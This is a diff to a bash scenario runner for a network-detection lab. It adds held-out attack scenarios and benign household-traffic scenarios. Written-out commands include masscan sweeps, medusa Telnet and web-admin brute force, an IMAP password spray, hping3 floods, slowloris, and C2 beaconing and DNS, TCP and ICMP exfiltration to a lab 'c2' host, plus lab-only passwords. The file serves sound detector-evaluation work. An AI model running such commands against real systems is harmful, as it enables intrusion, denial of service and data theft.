@@ -16,7 +16,11 @@ ALL_SCENARIOS=(benign_web benign_ssh port_scan service_scan ssh_bruteforce syn_f
   http_flood_slow beacon_slow_http beacon_tls beacon_udp dns_tunnel_b32 dns_tunnel_short
   exfil_chunked exfil_drip
   benign_periodic benign_backup benign_dns_heavy benign_ssh_admin
-  ftp_bruteforce_fast http_flood_sustained benign_ftp)
+  ftp_bruteforce_fast http_flood_sustained benign_ftp
+  t2_telnet_sweep t2_ping_sweep t2_lateral_smb t2_version_light t2_slow_scan
+  t2_telnet_brute t2_webadmin_brute t2_imap_spray t2_udp_flood t2_slowloris t2_icmp_flood
+  t2_dns_beacon t2_beacon_long t2_beacon_jitter t2_exfil_dns t2_exfil_burst t2_exfil_icmp
+  b2_tv_stream b2_nas_sync b2_game_udp b2_phone_mail b2_speaker_heartbeat b2_update_download)
 
 # Variant sets (docs/CONTRACT.md "Evaluation protocol"). dev = what detectors may be tuned on;
 # test = held-out variants with different rates/intervals/ports/domains/protocols, only for final
@@ -31,19 +35,37 @@ TEST_SCENARIOS=(ssh_bruteforce_slow ftp_bruteforce port_scan_connect port_scan_s
 # shellcheck disable=SC2034
 BENIGN_SCENARIOS=(benign_web benign_ssh benign_periodic benign_backup benign_dns_heavy benign_ssh_admin
   benign_ftp)
+# test_v2 = blind held-out set (README "test_v2"): written from the attacker's side without looking at
+# the detectors, their thresholds or any results. Never tune on it. benign_v2 = its household look-alikes.
+# shellcheck disable=SC2034
+TEST_V2_SCENARIOS=(t2_telnet_sweep t2_ping_sweep t2_lateral_smb t2_version_light t2_slow_scan
+  t2_telnet_brute t2_webadmin_brute t2_imap_spray t2_udp_flood t2_slowloris t2_icmp_flood
+  t2_dns_beacon t2_beacon_long t2_beacon_jitter t2_exfil_dns t2_exfil_burst t2_exfil_icmp)
+# shellcheck disable=SC2034
+BENIGN_V2_SCENARIOS=(b2_tv_stream b2_nas_sync b2_game_udp b2_phone_mail b2_speaker_heartbeat
+  b2_update_download)
 
 # Lab addresses (fixed in lab/docker-compose.yml).
 #   lab 10.77.0.0/16: victim .0.10, client .0.20, attacker .0.66, router .0.254 (home DNS)
 #   ext 100.66.0.0/16 (pretend internet, behind the router): c2 .0.99, backup .0.50, cloud (NTP/updates)
 #   .0.80; exfiltration drops 100.66.<repeat>.<100+index> (an alias added to c2 for that run only)
+#   test_v2: household 10.77.0.30-.49 (NAS .40), isp 100.66.0.120-.124 (CDN, game, mail, speaker, updates)
 VICTIM_IP=10.77.0.10
 ROUTER_IP=10.77.0.254
 C2_IP=100.66.0.99
 BACKUP_IP=100.66.0.50
 CLOUD_IP=100.66.0.80
 EXT_PREFIX=100.66.
+NAS_IP=10.77.0.40          # household NAS (SMB-like :445)
+CDN_IP=100.66.0.120        # isp: video CDN
+GAME_IP=100.66.0.121       # isp: game server (UDP 3074)
+MAIL_IP=100.66.0.122       # isp: mail provider (IMAP 143/993)
+SPEAKER_IP=100.66.0.123    # isp: smart-speaker cloud (TCP 8883)
+UPDATE_IP=100.66.0.124     # isp: software-update CDN
 LAB_PASSWORD=sunshine      # lab-only weak password of `labuser` on the victim (see victim.Dockerfile)
 SEED=${SEED:-1}            # base seed of the scenario scripts' jitter/payload RNGs (run_scenarios.sh --seed)
+# Victim login services for test_v2 (Telnet, IMAP, web admin). Neither account is in any wordlist.
+V2_SERVICES="python3 -u /lab/login_services.py --telnet 23 --imap 143 --http-basic 8081 --users labuser:$LAB_PASSWORD,admin:Cam-9f2k-Lab"
 # attack_log.csv columns (score.py reads them by name; adaptivity_demo.sh reads column 6 = target_ip)
 # shellcheck disable=SC2034
 ATTACK_LOG_HEADER="scenario,label,start_utc,end_utc,attacker_ip,target_ip,command,set,src_alias,peers,seed"
@@ -78,7 +100,7 @@ api() {
 lab_exec() { "${LAB[@]}" exec -T "$1" bash -c "$2"; }
 
 # Give a container a per-scenario source IP on its lab NIC and route traffic to each <dst> from it
-# (ext hosts via the lab router, lab hosts on-link).
+# (ext hosts via the lab router, lab hosts on-link). A <dst> may be a CIDR (test_v2 sweeps).
 # Unique source IPs make attribution exact and stop the console's alert de-duplication
 # (one alert per src/dst/tier/kind per window) from hiding a later scenario's detection.
 # shellcheck disable=SC2016  # expanded inside the container, not here
@@ -90,10 +112,11 @@ set_source() { # <service> <alias> <dst>...
   shift 2
   cmd="$SRC_SETUP; ip addr add $alias_ip/16 dev \$lif 2>/dev/null || true"
   for d in "$@"; do
+    [[ "$d" == */* ]] || d="$d/32"
     if [[ "$d" == "$EXT_PREFIX"* ]]; then
-      cmd+="; ip route replace $d/32 via $ROUTER_IP dev \$lif src $alias_ip"
+      cmd+="; ip route replace $d via $ROUTER_IP dev \$lif src $alias_ip"
     else
-      cmd+="; ip route replace $d/32 dev \$lif src $alias_ip"
+      cmd+="; ip route replace $d dev \$lif src $alias_ip"
     fi
   done
   lab_exec "$svc" "$cmd"
@@ -101,18 +124,51 @@ set_source() { # <service> <alias> <dst>...
 clear_source() { # <service> <alias> <dst>...
   local svc="$1" alias_ip="$2" d cmd="$SRC_SETUP"
   shift 2
-  for d in "$@"; do cmd+="; ip route del $d/32 2>/dev/null || true"; done
+  for d in "$@"; do [[ "$d" == */* ]] || d="$d/32"; cmd+="; ip route del $d 2>/dev/null || true"; done
   lab_exec "$svc" "$cmd; ip addr del $alias_ip/16 dev \$lif 2>/dev/null || true" || true
   # victim: restore the default path to the pretend internet for its own (non-scenario) traffic
   [[ "$svc" == victim ]] && lab_exec victim "$SRC_SETUP; ip route replace ${EXT_PREFIX}0.0/16 via $ROUTER_IP dev \$lif" || true
 }
 
-# scenario_set <name> -> dev | test | benign
+# scenario_set <name> -> dev | test | benign | test_v2 | benign_v2
 scenario_set() {
   local s
   for s in "${DEV_SCENARIOS[@]}"; do [[ "$s" == "$1" ]] && { echo dev; return; }; done
   for s in "${TEST_SCENARIOS[@]}"; do [[ "$s" == "$1" ]] && { echo test; return; }; done
+  for s in "${TEST_V2_SCENARIOS[@]}"; do [[ "$s" == "$1" ]] && { echo test_v2; return; }; done
+  for s in "${BENIGN_V2_SCENARIOS[@]}"; do [[ "$s" == "$1" ]] && { echo benign_v2; return; }; done
   echo benign
+}
+
+# scenario_meta <name> -> "family|expected alert kind(s)|description" for the test_v2 / benign_v2
+# scenarios (score.py's SCENARIOS mirrors the family). Expected kinds use the console's kind names.
+scenario_meta() {
+  case "$1" in
+    t2_telnet_sweep) echo "scan|network_sweep|infected device: masscan SYN sweep of 4096 outside addresses on Telnet 23/2323 at 120 pps (Mirai-style)" ;;
+    t2_ping_sweep) echo "scan|network_sweep|compromised device: ICMP echo sweep of the home /24, 10 probes/s" ;;
+    t2_lateral_smb) echo "lateral|port_scan,network_sweep|lateral movement: TCP connect() scan of 79 LAN hosts on 445/139/3389/5985/22, 12 probes/s" ;;
+    t2_version_light) echo "scan|port_scan|nmap -sV --version-light -T3 on 8 ports (Telnet, IMAP, web admin, ...)" ;;
+    t2_slow_scan) echo "scan|port_scan|low-and-slow connect() scan: 20 ports, one every 10-40 s (random), ~7.5 min" ;;
+    t2_telnet_brute) echo "brute_force|brute_force|medusa Telnet brute force with IoT default credentials, 2 threads, up to 120 s" ;;
+    t2_webadmin_brute) echo "brute_force|brute_force|medusa HTTP basic-auth brute force on the camera web admin :8081, 3 threads, up to 90 s" ;;
+    t2_imap_spray) echo "brute_force|brute_force|IMAP password spray: 1 login per ~60 s across 8 accounts, ~7.5 min" ;;
+    t2_udp_flood) echo "dos|dos|hping3 UDP flood on game-server port 27015, 120 B payload, ~333 pps for 45 s" ;;
+    t2_slowloris) echo "http_dos|dos|slowloris: 150 half-open HTTP requests kept alive every ~12 s for 3 min" ;;
+    t2_icmp_flood) echo "dos|dos|hping3 ICMP echo flood, 1200 B payload, 400 pps for 30 s" ;;
+    t2_dns_beacon) echo "beaconing|botnet|DNS C2 beacon via the home resolver: A check-in every 20 s +-15 %, TXT task fetch every 4th, 6 min" ;;
+    t2_beacon_long) echo "beaconing|botnet|HTTPS-like TCP/8443 beacon every 90 s +-30 %, 8 min" ;;
+    t2_beacon_jitter) echo "beaconing|botnet|HTTP beacon to :8080 every 15 s +-50 %, 4 min" ;;
+    t2_exfil_dns) echo "dns_exfil|dns_tunnel,exfiltration|32 KB file exfiltrated as base64url (iodine-style) NULL queries via the home resolver, 4 q/s" ;;
+    t2_exfil_burst) echo "exfiltration|exfiltration|45 MB uploaded to TCP 9001 in 5 bursts of 6 x 1.5 MB, ~55 s apart" ;;
+    t2_exfil_icmp) echo "exfiltration|exfiltration|768 KB file smuggled out in 1000-byte ICMP echo payloads, 6 pings/s" ;;
+    b2_tv_stream) echo "benign|-|smart TV streaming video: ~2 MB segment every ~4 s from a CDN for 5 min (~110 MB down)" ;;
+    b2_nas_sync) echo "benign|-|NAS sync over SMB-like :445 on the LAN: 400 files (~85 MB) in 12 sessions at ~3 MB/s" ;;
+    b2_game_udp) echo "benign|-|game console: UDP bursts (~30 pps, 25-45 s matches) to a game server :3074 for 4 min" ;;
+    b2_phone_mail) echo "benign|-|phone checking 2 mail accounts over IMAP :993 every 5 min (8 min)" ;;
+    b2_speaker_heartbeat) echo "benign|-|smart speaker heartbeat to its cloud (TCP 8883) every 60 s +-2 % for 7 min" ;;
+    b2_update_download) echo "benign|-|software update: manifest check + 100 MB image from an update CDN at ~4 MB/s" ;;
+    *) echo "||" ;;
+  esac
 }
 
 # scenario_spec <name> <src_alias> [seed]
@@ -197,8 +253,66 @@ scenario_spec() {
       S_CMD="$py/exfil.py --host $BACKUP_IP --mode tcp --port 443 --total-mb 80 --chunk-kb 20480 --rate-kbps 900 --interval 3 --jitter 0.3 --seed $seed" ;;
     benign_dns_heavy) S_LABEL=benign; S_TIMEOUT=160   # 200 distinct normal names via the home resolver
       S_CMD="$py/benign_dns.py --server $ROUTER_IP --count 200 --duration 100 --seed $seed" ;;
+    # ------------------------------------------------------------------ test_v2 (blind held-out set)
+    # Recon / lateral movement from the "infected" victim (the agent sees all of its own probes).
+    t2_telnet_sweep) S_SERVICE=victim; S_PEERS=("${EXT_PREFIX}64.0/20"); S_TIMEOUT=140
+      # masscan bypasses the kernel: pin it to the lab NIC, the alias and the lab router's MAC.
+      S_CMD="$SRC_SETUP; masscan ${EXT_PREFIX}64.0/20 -p23,2323 --rate 120 --adapter \$lif --adapter-ip $src --router-ip $ROUTER_IP --seed $seed --wait 5 2>&1 | grep -v '^ *$' | tail -n 3" ;;
+    t2_ping_sweep) S_SERVICE=victim; S_PEERS=("10.77.0.0/24")
+      S_CMD="$py/sweep.py icmp --targets 10.77.0.1-254 --exclude $VICTIM_IP --rate 10 --seed $seed" ;;
+    t2_lateral_smb) S_SERVICE=victim; S_PEERS=("10.77.0.0/25")
+      S_CMD="$py/sweep.py tcp --targets 10.77.0.1-80 --exclude $VICTIM_IP --ports 445,139,3389,5985,22 --rate 12 --timeout 1.5 --seed $seed" ;;
+    # Recon / credential attacks / DoS from the attacker against the victim.
+    t2_version_light)
+      S_CMD="nmap -sV --version-light -Pn -n -T3 -p 21,22,23,80,143,443,3306,8081 -e eth0 -S $src $VICTIM_IP | tail -n 12" ;;
+    t2_slow_scan) S_TIMEOUT=500
+      S_CMD="$py/slow_scan.py --target $VICTIM_IP --ports 21,22,23,25,53,80,110,139,143,443,445,554,1883,3306,3389,5900,8000,8081,8443,9000 --min-delay 10 --max-delay 40 --duration 460 --seed $seed" ;;
+    t2_telnet_brute) S_TIMEOUT=140
+      S_CMD="timeout 120 medusa -h $VICTIM_IP -M telnet -U /lab/users_v2.txt -P /lab/passwords_v2.txt -t 2 -f 2>&1 | tail -n 3 || true" ;;
+    t2_webadmin_brute) S_TIMEOUT=110
+      S_CMD="timeout 90 medusa -h $VICTIM_IP -n 8081 -M http -m DIR:/admin -U /lab/users_v2.txt -P /lab/passwords_v2.txt -t 3 -f 2>&1 | tail -n 3 || true" ;;
+    t2_imap_spray) S_TIMEOUT=480
+      S_CMD="$py/imap_client.py spray --host $VICTIM_IP --port 143 --users alice,bob,carol,dave,erin,frank,grace,henry --passwords Winter2026,Welcome1,Password123 --interval 60 --jitter 0.1 --duration 450 --seed $seed" ;;
+    t2_udp_flood) S_TIMEOUT=70
+      S_CMD="timeout 55 hping3 -q -I eth0 --udp -p 27015 -d 120 -i u3000 -c 15000 -a $src $VICTIM_IP 2>&1 | tail -n 2 || true" ;;
+    t2_slowloris) S_TIMEOUT=210
+      S_CMD="$py/slowloris.py --target $VICTIM_IP --port 80 --sockets 150 --interval 12 --duration 180 --open-rate 10 --seed $seed" ;;
+    t2_icmp_flood) S_TIMEOUT=60
+      S_CMD="timeout 40 hping3 -q -I eth0 --icmp -d 1200 -i u2500 -c 12000 -a $src $VICTIM_IP 2>&1 | tail -n 2 || true" ;;
+    # C2 and exfiltration from the compromised victim.
+    t2_dns_beacon) S_SERVICE=victim; S_PEERS=("$ROUTER_IP"); S_TIMEOUT=390
+      S_CMD="$py/dns_beacon.py --server $ROUTER_IP --domain cdn-telemetry.example --interval 20 --jitter 0.15 --task-every 4 --duration 360 --seed $seed" ;;
+    t2_beacon_long) S_SERVICE=victim; S_PEERS=("$C2_IP"); S_TIMEOUT=520
+      S_CMD="$py/beacon.py --c2 $C2_IP --duration 480 --interval 90 --jitter 0.3 --proto tcp --port 8443 --seed $seed" ;;
+    t2_beacon_jitter) S_SERVICE=victim; S_PEERS=("$C2_IP"); S_TIMEOUT=270
+      S_CMD="$py/beacon.py --c2 $C2_IP --duration 240 --interval 15 --jitter 0.5 --proto http --port 8080 --path /wp-content/plugins/update.php --seed $seed" ;;
+    t2_exfil_dns) S_SERVICE=victim; S_PEERS=("$ROUTER_IP"); S_TIMEOUT=170
+      S_CMD="$py/dns_tunnel.py --server $ROUTER_IP --duration 150 --rate 4 --domain d.img-cache.example --encoding b64u --label-len 63 --bytes-per-query 140 --total-bytes 32768 --qtypes NULL --seed $seed" ;;
+    t2_exfil_burst) S_SERVICE=victim; S_PEERS=("$drop"); S_TIMEOUT=330
+      S_CMD="$py/exfil.py --host $drop --mode tcp --port 9001 --total-mb 45 --chunk-kb 1536 --burst 6 --interval 55 --jitter 0.2 --seed $seed" ;;
+    t2_exfil_icmp) S_SERVICE=victim; S_PEERS=("$drop"); S_TIMEOUT=170
+      S_CMD="$py/icmp_exfil.py --host $drop --file-kb 768 --payload 1000 --rate 6 --seed $seed" ;;
+    # ------------------------------------------------------------------ benign_v2 (household devices = the victim)
+    b2_tv_stream) S_SERVICE=victim; S_LABEL=benign; S_PEERS=("$CDN_IP"); S_TIMEOUT=330
+      S_CMD="$py/download.py stream --host $CDN_IP --duration 300 --segment-kb 2048 --interval 4 --jitter 0.1 --seed $seed" ;;
+    b2_nas_sync) S_SERVICE=victim; S_LABEL=benign; S_PEERS=("$NAS_IP"); S_TIMEOUT=200
+      S_CMD="$py/nas_sync.py --host $NAS_IP --port 445 --folders 12 --files 400 --total-mb 150 --rate-kbps 3072 --seed $seed" ;;
+    b2_game_udp) S_SERVICE=victim; S_LABEL=benign; S_PEERS=("$GAME_IP"); S_TIMEOUT=270
+      S_CMD="$py/game_udp.py --host $GAME_IP --port 3074 --duration 240 --pps 30 --seed $seed" ;;
+    b2_phone_mail) S_SERVICE=victim; S_LABEL=benign; S_PEERS=("$MAIL_IP"); S_TIMEOUT=500
+      S_CMD="$py/imap_client.py check --host $MAIL_IP --port 993 --accounts mum@home.lab:Tulip-Garden-58,dad@home.lab:blue.Kite.2019 --interval 300 --jitter 0.05 --duration 470 --seed $seed" ;;
+    b2_speaker_heartbeat) S_SERVICE=victim; S_LABEL=benign; S_PEERS=("$SPEAKER_IP"); S_TIMEOUT=450
+      S_CMD="$py/beacon.py --c2 $SPEAKER_IP --duration 420 --interval 60 --jitter 0.02 --proto tcp --port 8883 --seed $seed" ;;
+    b2_update_download) S_SERVICE=victim; S_LABEL=benign; S_PEERS=("$UPDATE_IP"); S_TIMEOUT=90
+      S_CMD="$py/download.py update --host $UPDATE_IP --total-mb 100 --rate-kbps 4096 --seed $seed" ;;
     *) die "no spec for scenario $name" ;;
   esac
+  # test_v2 / benign_v2 victim-side scenarios set S_SERVICE=victim and S_PEERS above.
+  if [[ "$name" == t2_* || "$name" == b2_* ]] && [[ "$S_SERVICE" == victim ]]; then
+    S_TARGET="$src"; S_ATTACKER="${S_PEERS[0]}"
+    [[ "$name" == t2_exfil_burst || "$name" == t2_exfil_icmp ]] && [[ "$drop" != "$C2_IP" ]] && S_DROP="$drop"
+    return 0
+  fi
   # Victim-side scenarios: the alias lives on the victim, the peer is outside.
   case "$name" in
     beacon* | exfil* | dns_tunnel* | benign_periodic | benign_backup | benign_dns_heavy)
@@ -313,6 +427,41 @@ PY"
   sleep "$GAP"
 }
 
+# v2_services <name>: the victim's test_v2 login services (Telnet :23, IMAP :143, web admin :8081)
+# run only while a test_v2/benign_v2 scenario runs, so dev/test scenarios see the old set of open ports.
+v2_services() {
+  case "$(scenario_set "$1")" in
+    test_v2 | benign_v2)
+      lab_exec victim "kill -0 \$(cat /run/v2svc.pid 2>/dev/null) 2>/dev/null || { setsid $V2_SERVICES \
+        >>/var/log/login_services.log 2>&1 </dev/null & echo \$! >/run/v2svc.pid; sleep 1; }" ;;
+    *) lab_exec victim "[[ -f /run/v2svc.pid ]] && kill \$(cat /run/v2svc.pid) 2>/dev/null; rm -f /run/v2svc.pid" || true ;;
+  esac
+}
+
+# Traffic check (run_scenarios.sh --traffic-check): count, on the victim's lab NIC, the packets to or
+# from the run's alias with lab/scripts/pktcount.py. It shows only that the scenario produced traffic
+# the agent could capture; it never reads the console. One JSON line per run in $TRAFFIC_LOG.
+traffic_check_start() { # <alias>
+  lab_exec victim "$SRC_SETUP; rm -f /tmp/pktcount.json; setsid python3 /lab/pktcount.py --iface \$lif \
+    --host $1 --out /tmp/pktcount.json >/dev/null 2>&1 </dev/null & sleep 1"
+}
+traffic_check_stop() { # <name> <alias> <start> <end>
+  local summary
+  lab_exec victim "pkill -TERM -f '[p]ktcount.py'; for _ in 1 2 3 4 5 6; do \
+    [[ -s /tmp/pktcount.json ]] && break; sleep 0.5; done; cat /tmp/pktcount.json 2>/dev/null" >"$WORK/pc.json" || true
+  summary="$(python3 -c 'import json,sys
+d=json.load(open(sys.argv[1]))
+d.update(scenario=sys.argv[2], alias=sys.argv[3], start_utc=sys.argv[4], end_utc=sys.argv[5])
+print(json.dumps(d))' "$WORK/pc.json" "$1" "$2" "$3" "$4" 2>/dev/null)" || summary=""
+  if [[ -n "$summary" ]]; then
+    printf '%s\n' "$summary" >>"$TRAFFIC_LOG"
+    log "  traffic check: $(python3 -c 'import json,sys; d=json.loads(sys.argv[1])
+print("%(packets)s pkts, %(bytes)s B, %(peers)s peers, %(five_tuples)s 5-tuples, top %(top)s" % d)' "$summary")"
+  else
+    log "  traffic check: no capture summary"
+  fi
+}
+
 # run_scenario <name> <repeat-octet> <attack_log> <progress-label>
 # Runs one scenario from its own alias 10.77.<octet>.<100+index> and appends its window to the log.
 run_scenario() {
@@ -322,14 +471,17 @@ run_scenario() {
   seed=$(( SEED * 10000 + r * 100 + idx ))   # reproducible jitter/payloads per scenario and repeat
   scenario_spec "$name" "$alias_ip" "$seed"
   log "$label $name ($S_LABEL, $(scenario_set "$name")) from $alias_ip via $S_SERVICE"
+  v2_services "$name"
   set_source "$S_SERVICE" "$alias_ip" "${S_PEERS[@]}"
   [[ -n "$S_DROP" ]] && lab_exec c2 "$EXT_SETUP; ip addr add $S_DROP/32 dev \$eif 2>/dev/null || true"
+  [[ "${TRAFFIC_CHECK:-0}" == 1 ]] && traffic_check_start "$alias_ip"
   start="$(now_utc)"
   if ! lab_exec "$S_SERVICE" "timeout $S_TIMEOUT bash -c $(printf '%q' "$S_CMD")" >"$WORK/scn.out" 2>&1; then
     log "  (command exited non-zero; continuing)"
   fi
   end="$(now_utc)"
   sed 's/^/    | /' "$WORK/scn.out" | tail -n 4 >&2
+  [[ "${TRAFFIC_CHECK:-0}" == 1 ]] && traffic_check_stop "$name" "$alias_ip" "$start" "$end"
   clear_source "$S_SERVICE" "$alias_ip" "${S_PEERS[@]}"
   [[ -n "$S_DROP" ]] && { lab_exec c2 "$EXT_SETUP; ip addr del $S_DROP/32 dev \$eif 2>/dev/null || true" || true; }
   printf '%s,%s,%s,%s,%s,%s,%s,%s,%s,%s,%s\n' "$name" "$S_LABEL" "$start" "$end" "$S_ATTACKER" "$S_TARGET" \
